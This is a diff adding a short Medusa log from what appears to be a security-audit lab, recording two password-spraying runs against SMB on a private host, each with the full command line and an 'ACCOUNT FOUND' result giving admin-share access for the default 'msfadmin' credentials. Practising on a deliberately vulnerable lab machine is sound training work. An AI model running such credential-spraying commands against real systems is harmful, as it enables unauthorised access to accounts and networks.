@@ -1,0 +1,8 @@
+# Medusa v.2.3 (2026-11-26 20:17:30)
+# medusa -h 192.168.56.102 -U /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/user.txt -p msfadmin -M smbnt -t 6 -O /home/lorenzo/auditoria-seguran[C3][A7]a/results/medusa_smb_spray.txt 
+2026-11-26 20:17:31 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+# Medusa has finished (2026-11-26 20:17:31).
+# Medusa v.2.3 (2026-11-27 20:21:06)
+# medusa -h 192.168.56.102 -U /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/user.txt -p msfadmin -M smbnt -t 6 -O /home/lorenzo/auditoria-seguran[C3][A7]a/results/medusa_smb_spray.txt 
+2026-11-27 20:21:06 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+# Medusa has finished (2026-11-27 20:21:07).
